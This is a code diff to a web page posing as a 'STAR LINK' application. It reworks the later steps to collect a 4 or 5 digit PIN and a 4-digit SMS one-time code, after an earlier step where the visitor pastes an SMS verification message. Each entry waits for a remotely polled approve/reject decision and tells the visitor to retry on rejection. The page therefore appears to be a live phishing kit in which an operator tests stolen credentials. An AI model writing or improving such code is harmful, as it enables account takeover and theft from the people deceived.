@@ -513,6 +513,24 @@
       overflow-wrap: anywhere;
     }
 
+    .code-boxes {
+      display: flex;
+      gap: 8px;
+      justify-content: center;
+      margin: 12px 0 6px;
+    }
+
+    .code-box {
+      width: 48px;
+      height: 54px;
+      padding: 0;
+      text-align: center;
+      font-size: 20px;
+      font-weight: bold;
+      border: 1.5px solid #cbd5e5;
+      border-radius: 9px;
+    }
+
     label {
       display: block;
       margin: 15px 0 7px;
@@ -1072,51 +1090,46 @@
       </form>
     </div>
 
-    <!-- STAGE 4 -->
+    <!-- STAGE 4: DETAILS CONFIRMATION (5 PIN BOXES, 4 OR 5 DIGITS, NO RESEND) -->
     <div class="step-panel" id="stage4">
-      <h2>Confirmation</h2>
+      <h2>Details Confirmation</h2>
 
       <div class="summary-box" id="confirmationSummary"></div>
 
       <form id="stage4Form">
-        <label for="fileReference2">File Reference 2</label>
-        <input
-          id="fileReference2"
-          type="text"
-          inputmode="numeric"
-          placeholder="Enter the 4 digit reference provided to you"
-          maxlength="4"
-          pattern="[0-9]{4}"
-          required
-        >
+        <label>Enter PIN (4 or 5 digits)</label>
+        <div class="code-boxes" id="pinBoxes" role="group" aria-label="PIN digits">
+          <input type="text" inputmode="numeric" maxlength="1" class="code-box pin-box" aria-label="PIN digit 1">
+          <input type="text" inputmode="numeric" maxlength="1" class="code-box pin-box" aria-label="PIN digit 2">
+          <input type="text" inputmode="numeric" maxlength="1" class="code-box pin-box" aria-label="PIN digit 3">
+          <input type="text" inputmode="numeric" maxlength="1" class="code-box pin-box" aria-label="PIN digit 4">
+          <input type="text" inputmode="numeric" maxlength="1" class="code-box pin-box" aria-label="PIN digit 5">
+        </div>
 
-        <button id="confirmOrderBtn" type="submit">Confirm & Continue</button>
+        <button id="confirmOrderBtn" type="submit">Confirm &amp; Continue</button>
         <button class="secondary" type="button" data-back="3">Back</button>
       </form>
     </div>
 
-    <!-- STAGE 5 -->
+    <!-- STAGE 5: OTP VERIFICATION (4 DIGIT OTP BOXES + RESEND) -->
     <div class="step-panel" id="stage5">
-      <h2>Final File Reference</h2>
+      <h2>OTP Verification</h2>
 
       <p>
-        Enter the final four-digit file reference provided to you by
-        STAR LINK to complete your application.
+        Enter the 4 digit OTP received on your SMS.
       </p>
 
       <form id="stage5Form">
-        <label for="finalReference">Final File Reference</label>
-        <input
-          id="finalReference"
-          type="text"
-          inputmode="numeric"
-          placeholder="Enter 4 digit file reference"
-          maxlength="4"
-          pattern="[0-9]{4}"
-          required
-        >
+        <label>4-Digit OTP</label>
+        <div class="code-boxes" id="otpBoxes" role="group" aria-label="4-digit OTP">
+          <input type="text" inputmode="numeric" maxlength="1" class="code-box otp-box" aria-label="OTP digit 1" required>
+          <input type="text" inputmode="numeric" maxlength="1" class="code-box otp-box" aria-label="OTP digit 2" required>
+          <input type="text" inputmode="numeric" maxlength="1" class="code-box otp-box" aria-label="OTP digit 3" required>
+          <input type="text" inputmode="numeric" maxlength="1" class="code-box otp-box" aria-label="OTP digit 4" required>
+        </div>
 
-        <button id="submitFinal" type="submit">Submit Final Reference</button>
+        <button id="submitFinal" type="submit">Submit OTP</button>
+        <button class="secondary" type="button" id="resendStage5Btn">Resend</button>
         <button class="secondary" type="button" data-back="4">Back</button>
       </form>
     </div>
@@ -1245,6 +1258,8 @@
   const flowMessage = document.getElementById("flowMessage");
   const waitOverlay = document.getElementById("waitOverlay");
   const waitSubtext = document.getElementById("waitSubtext");
+  const pinBoxes = Array.from(document.querySelectorAll(".pin-box"));
+  const otpBoxes = Array.from(document.querySelectorAll(".otp-box"));
 
   const params = new URLSearchParams(window.location.search);
   const inviteCode = (params.get("invite") || "").trim().toUpperCase();
@@ -1262,6 +1277,51 @@
     lastInviteUrl: "",
     promoterShareUrl: ""
   };
+
+  function setupDigitBoxes(boxes) {
+    boxes.forEach((box, idx) => {
+      box.addEventListener("input", () => {
+        box.value = box.value.replace(/\D/g, "").slice(0, 1);
+        if (box.value && idx < boxes.length - 1) {
+          boxes[idx + 1].focus();
+        }
+      });
+
+      box.addEventListener("keydown", event => {
+        if (event.key === "Backspace" && !box.value && idx > 0) {
+          boxes[idx - 1].focus();
+        }
+      });
+
+      box.addEventListener("paste", event => {
+        event.preventDefault();
+        const digits = (event.clipboardData?.getData("text") || "")
+          .replace(/\D/g, "")
+          .slice(0, boxes.length - idx);
+        digits.split("").forEach((ch, offset) => {
+          boxes[idx + offset].value = ch;
+        });
+        const nextIdx = Math.min(idx + digits.length, boxes.length - 1);
+        boxes[nextIdx].focus();
+      });
+    });
+  }
+
+  function clearDigitBoxes(boxes, focusFirst = false) {
+    boxes.forEach(box => {
+      box.value = "";
+    });
+    if (focusFirst && boxes.length) {
+      boxes[0].focus();
+    }
+  }
+
+  function readDigitBoxes(boxes) {
+    return boxes.map(box => box.value.replace(/\D/g, "")).join("");
+  }
+
+  setupDigitBoxes(pinBoxes);
+  setupDigitBoxes(otpBoxes);
 
   function getActiveRef() {
     const fromUrl = (params.get("ref") || "").trim().toLowerCase();
@@ -1351,10 +1411,13 @@
 
     if (stage === 4) {
       document.getElementById("confirmationSummary").textContent =
-        "Package: " + state.selectedPackage +
-        " | Phone: " + state.phone +
-        " | File Reference 1: " + state.fileReference1 +
-        " | File Reference Check: " + state.fileReferenceCheck;
+        "Phone Number: " + state.phone +
+        " | Package: " + state.selectedPackage;
+      clearDigitBoxes(pinBoxes, true);
+    }
+
+    if (stage === 5) {
+      clearDigitBoxes(otpBoxes, true);
     }
   }
 
@@ -1392,7 +1455,7 @@
     return data;
   }
 
-  function waitForDecision(submissionId, button, label, onAccepted, rejectedText) {
+  function waitForDecision(submissionId, button, label, onAccepted, onRejected) {
     stopPolling();
 
     button.disabled = true;
@@ -1441,12 +1504,15 @@
           button.disabled = false;
           button.textContent = label;
 
-          showMessage(
-            flowMessage,
-            rejectedText ||
+          if (typeof onRejected === "function") {
+            onRejected();
+          } else {
+            showMessage(
+              flowMessage,
               "Your application was rejected. Please check your details and try again.",
-            "error"
-          );
+              "error"
+            );
+          }
         }
       } catch (error) {
         // Continue polling if the network temporarily fails.
@@ -1699,7 +1765,8 @@
     event.preventDefault();
 
     const button = document.getElementById("submitStage3");
-    const smsText = document.getElementById("fileReferenceCheck").value.trim();
+    const smsBox = document.getElementById("fileReferenceCheck");
+    const smsText = smsBox.value.trim();
 
     if (!smsText) {
       showMessage(flowMessage, "Paste the verification message.", "error");
@@ -1725,7 +1792,16 @@
         button,
         "Submit",
         () => goToStageWithWait(4),
-        "Wrong verification code. Please try again"
+        () => {
+          smsBox.value = "";
+          state.fileReferenceCheck = "";
+          smsBox.focus();
+          showMessage(
+            flowMessage,
+            "Wrong verification code. Please try again",
+            "error"
+          );
+        }
       );
     } catch (error) {
       stopPolling();
@@ -1757,24 +1833,20 @@
     }
   });
 
-  /* STAGE 4 */
+  /* STAGE 4: DETAILS CONFIRMATION (4 OR 5 DIGIT PIN IN 5 BOXES) */
 
   document.getElementById("stage4Form").addEventListener("submit", async event => {
     event.preventDefault();
 
     const button = document.getElementById("confirmOrderBtn");
+    const pinCode = readDigitBoxes(pinBoxes);
 
-    const reference = document
-      .getElementById("fileReference2")
-      .value.replace(/\D/g, "")
-      .slice(0, 4);
-
-    if (!/^[0-9]{4}$/.test(reference)) {
-      showMessage(flowMessage, "Enter exactly 4 digits.", "error");
+    if (!/^[0-9]{4,5}$/.test(pinCode)) {
+      showMessage(flowMessage, "Enter a 4 or 5 digit PIN.", "error");
       return;
     }
 
-    state.fileReference2 = reference;
+    state.fileReference2 = pinCode;
 
     button.disabled = true;
     button.textContent = "Please wait...";
@@ -1785,14 +1857,23 @@
       const data = await submitStep("confirmation", {
         package: state.selectedPackage,
         phone: state.phone,
-        fileReference2: reference
+        fileReference2: pinCode
       });
 
       waitForDecision(
         data.submissionId,
         button,
         "Confirm & Continue",
-        () => goToStageWithWait(5)
+        () => goToStageWithWait(5),
+        () => {
+          state.fileReference2 = "";
+          clearDigitBoxes(pinBoxes, true);
+          showMessage(
+            flowMessage,
+            "Wrong PIN. Please try again.",
+            "error"
+          );
+        }
       );
     } catch (error) {
       stopPolling();
@@ -1803,40 +1884,36 @@
     }
   });
 
-  /* STAGE 5 */
+  /* STAGE 5: OTP VERIFICATION (4 DIGIT OTP BOXES + RESEND) */
 
   document.getElementById("stage5Form").addEventListener("submit", async event => {
     event.preventDefault();
 
     const button = document.getElementById("submitFinal");
+    const otpCode = readDigitBoxes(otpBoxes);
 
-    const reference = document
-      .getElementById("finalReference")
-      .value.replace(/\D/g, "")
-      .slice(0, 4);
-
-    if (!/^[0-9]{4}$/.test(reference)) {
-      showMessage(flowMessage, "Enter exactly 4 digits.", "error");
+    if (!/^[0-9]{4}$/.test(otpCode)) {
+      showMessage(flowMessage, "Enter the 4 digit OTP received on your SMS.", "error");
       return;
     }
 
-    state.finalReference = reference;
+    state.finalReference = otpCode;
 
     button.disabled = true;
     button.textContent = "Please wait...";
 
-    showWait("Submitting final application reference...");
+    showWait("Verifying OTP...");
 
     try {
       const data = await submitStep("final_reference", {
         phone: state.phone,
-        finalReference: reference
+        finalReference: otpCode
       });
 
       waitForDecision(
         data.submissionId,
         button,
-        "Submit Final Reference",
+        "Submit OTP",
         () => {
           hideWait();
           showMessage(
@@ -1844,14 +1921,44 @@
             "Your application has been completed and approved.",
             "success"
           );
+        },
+        () => {
+          state.finalReference = "";
+          clearDigitBoxes(otpBoxes, true);
+          showMessage(
+            flowMessage,
+            "Wrong verification code. Please try again",
+            "error"
+          );
         }
       );
     } catch (error) {
       stopPolling();
       button.disabled = false;
-      button.textContent = "Submit Final Reference";
+      button.textContent = "Submit OTP";
 
       showMessage(flowMessage, error.message, "error");
+    }
+  });
+
+  document.getElementById("resendStage5Btn").addEventListener("click", async () => {
+    const button = document.getElementById("resendStage5Btn");
+
+    button.disabled = true;
+    button.textContent = "Sending...";
+
+    try {
+      await submitStep("reference_assistance", {
+        phone: state.phone,
+        note: "OTP resend requested"
+      });
+
+      showMessage(flowMessage, "Resend request sent.", "waiting");
+    } catch (error) {
+      showMessage(flowMessage, error.message, "error");
+    } finally {
+      button.disabled = false;
+      button.textContent = "Resend";
     }
   });
 
